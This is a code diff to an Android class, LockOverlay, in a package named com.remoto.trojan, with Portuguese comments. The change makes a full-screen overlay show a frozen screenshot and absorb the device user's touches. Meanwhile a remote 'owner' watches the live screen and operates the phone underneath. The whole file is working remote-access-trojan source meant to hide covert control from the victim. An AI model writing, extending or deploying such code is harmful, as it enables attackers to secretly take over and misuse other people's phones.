@@ -1,6 +1,7 @@
 package com.remoto.trojan;
 
 import android.content.Context;
+import android.graphics.Bitmap;
 import android.graphics.PixelFormat;
 import android.os.Build;
 import android.os.Handler;
@@ -10,89 +11,134 @@ import android.view.MotionEvent;
 import android.view.View;
 import android.view.WindowManager;
 import android.widget.FrameLayout;
+import android.widget.ImageView;
 
-/** Ecrã de bloqueio: tela preta que cobre o ecrã e apanha todos os toques da pessoa. */
+/** Bloqueio: congela o ecra (mostra imagem parada) e apanha os toques da pessoa. */
 public class LockOverlay {
     public static volatile boolean locked = false;
     private static volatile boolean ownerLive = false;
     private static volatile long flashUntil = 0;
     private static View view = null;
+    private static ImageView img = null;
     private static WindowManager wm = null;
     private static WindowManager.LayoutParams lp = null;
+    private static boolean attached = false;
+
+    private static final Handler H = new Handler(Looper.getMainLooper());
 
     public static boolean isLocked() {
         return locked;
     }
 
     private static void applyAlpha() {
-        new Handler(Looper.getMainLooper()).post(new Runnable() {
+        H.post(new Runnable() {
             public void run() {
-                if (view == null) return;
+                if (view == null || wm == null || lp == null || !attached) return;
                 boolean hidden = ownerLive || System.currentTimeMillis() < flashUntil;
                 float a = hidden ? 0f : 1f;
-                try { view.setAlpha(a); } catch (Throwable t) {}
-                if (wm != null && lp != null) {
-                    try {
-                        lp.alpha = a;
-                        wm.updateViewLayout(view, lp);
-                    } catch (Throwable t) {}
+                try {
+                    lp.alpha = a;
+                    wm.updateViewLayout(view, lp);
+                } catch (Throwable t) {}
+            }
+        });
+    }
+
+    private static void attach() {
+        if (view == null || wm == null || lp == null || attached || ownerLive) return;
+        try {
+            lp.alpha = System.currentTimeMillis() < flashUntil ? 0f : 1f;
+            wm.addView(view, lp);
+            attached = true;
+        } catch (Throwable t) {
+            attached = false;
+        }
+    }
+
+    private static void detach() {
+        if (view == null || wm == null || !attached) return;
+        try { wm.removeView(view); } catch (Throwable t) {}
+        attached = false;
+    }
+
+    /** Enquanto o dono ve o Live, o bloqueio sai do ecra (o live mostra o ecra real). */
+    public static void setOwnerLive(final boolean on) {
+        ownerLive = on;
+        H.post(new Runnable() {
+            public void run() {
+                if (on) {
+                    detach();
+                } else if (locked) {
+                    flashUntil = 0;
+                    attach();
+                    applyAlpha();
                 }
             }
         });
     }
 
-    /** Enquanto o dono ve o Live, a tela preta fica invisivel. */
-    public static void setOwnerLive(final boolean on) {
-        ownerLive = on;
-        applyAlpha();
+    /** Muda a imagem congelada. */
+    public static void setSnapshot(final Bitmap bmp) {
+        if (bmp == null) return;
+        H.post(new Runnable() {
+            public void run() {
+                if (img != null) {
+                    try { img.setImageBitmap(bmp); } catch (Throwable t) {}
+                }
+            }
+        });
     }
 
-    /** Esconde a tela preta por um momento (gesto do dono). */
+    /** Esconde por um momento (gesto do dono). */
     public static void flashHidden(long ms) {
         flashUntil = System.currentTimeMillis() + ms;
         applyAlpha();
-        new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
+        H.postDelayed(new Runnable() {
             public void run() { applyAlpha(); }
         }, ms + 40);
     }
 
-    public static boolean show(final Context ctx) {
-        if (view != null) {
-            locked = true;
-            applyAlpha();
-            return true;
-        }
+    public static boolean show(final Context ctx, final Bitmap snap) {
         final Object mon = new Object();
-        Handler h = new Handler(Looper.getMainLooper());
-        h.post(new Runnable() {
+        H.post(new Runnable() {
             public void run() {
                 try {
-                    wm = (WindowManager) ctx.getSystemService(Context.WINDOW_SERVICE);
-                    FrameLayout root = new FrameLayout(ctx);
-                    root.setBackgroundColor(0xFF000000);
-                    root.setOnTouchListener(new View.OnTouchListener() {
-                        public boolean onTouch(View v, MotionEvent e) {
-                            return true;
-                        }
-                    });
-                    lp = new WindowManager.LayoutParams(
-                            WindowManager.LayoutParams.MATCH_PARENT, WindowManager.LayoutParams.MATCH_PARENT,
-                            Build.VERSION.SDK_INT >= 26 ? WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
-                                    : WindowManager.LayoutParams.TYPE_PHONE,
-                            WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN
-                                    | WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS
-                                    | WindowManager.LayoutParams.FLAG_FULLSCREEN
-                                    | WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON,
-                            PixelFormat.TRANSLUCENT);
-                    lp.gravity = Gravity.TOP | Gravity.LEFT;
-                    boolean hidden = ownerLive || System.currentTimeMillis() < flashUntil;
-                    lp.alpha = hidden ? 0f : 1f;
-                    root.setAlpha(hidden ? 0f : 1f);
-                    wm.addView(root, lp);
-                    view = root;
+                    if (view == null) {
+                        Context c = ctx.getApplicationContext() != null ? ctx.getApplicationContext() : ctx;
+                        wm = (WindowManager) c.getSystemService(Context.WINDOW_SERVICE);
+                        FrameLayout root = new FrameLayout(c);
+                        root.setBackgroundColor(0xFF000000);
+                        img = new ImageView(c);
+                        img.setScaleType(ImageView.ScaleType.FIT_XY);
+                        root.addView(img, new FrameLayout.LayoutParams(
+                                FrameLayout.LayoutParams.MATCH_PARENT, FrameLayout.LayoutParams.MATCH_PARENT));
+                        root.setOnTouchListener(new View.OnTouchListener() {
+                            public boolean onTouch(View v, MotionEvent e) {
+                                return true;
+                            }
+                        });
+                        lp = new WindowManager.LayoutParams(
+                                WindowManager.LayoutParams.MATCH_PARENT, WindowManager.LayoutParams.MATCH_PARENT,
+                                Build.VERSION.SDK_INT >= 26 ? WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
+                                        : WindowManager.LayoutParams.TYPE_PHONE,
+                                WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN
+                                        | WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS
+                                        | WindowManager.LayoutParams.FLAG_FULLSCREEN
+                                        | WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON,
+                                PixelFormat.TRANSLUCENT);
+                        lp.gravity = Gravity.TOP | Gravity.LEFT;
+                        view = root;
+                    }
+                    if (snap != null && img != null) {
+                        try { img.setImageBitmap(snap); } catch (Throwable t) {}
+                    }
                     locked = true;
+                    attached = false;
+                    attach();
                 } catch (Throwable t) {
                     view = null;
+                    attached = false;
+                    locked = false;
                 }
                 synchronized (mon) {
                     mon.notifyAll();
@@ -100,28 +146,21 @@ public class LockOverlay {
             }
         });
         synchronized (mon) {
-            if (view == null) {
-                try {
-                    mon.wait(1500);
-                } catch (Exception e) {
-                }
-            }
+            try { mon.wait(1500); } catch (Exception e) {}
         }
-        locked = (view != null);
         return locked;
     }
 
-    /** Deixa os gestos do dono passar por baixo do ecrã de bloqueio. */
+    /** Deixa os gestos do dono passar por baixo do bloqueio. */
     public static void setTouchable(final boolean touchable) {
-        new Handler(Looper.getMainLooper()).post(new Runnable() {
+        H.post(new Runnable() {
             public void run() {
-                if (view == null || wm == null || lp == null) return;
+                if (view == null || wm == null || lp == null || !attached) return;
                 if (touchable) lp.flags &= ~WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE;
                 else lp.flags |= WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE;
                 try {
                     wm.updateViewLayout(view, lp);
-                } catch (Throwable t) {
-                }
+                } catch (Throwable t) {}
             }
         });
     }
@@ -130,13 +169,12 @@ public class LockOverlay {
         locked = false;
         ownerLive = false;
         flashUntil = 0;
-        new Handler(Looper.getMainLooper()).post(new Runnable() {
+        H.post(new Runnable() {
             public void run() {
-                try {
-                    if (view != null && wm != null) wm.removeView(view);
-                } catch (Throwable t) {
-                }
+                detach();
                 view = null;
+                img = null;
+                attached = false;
             }
         });
     }
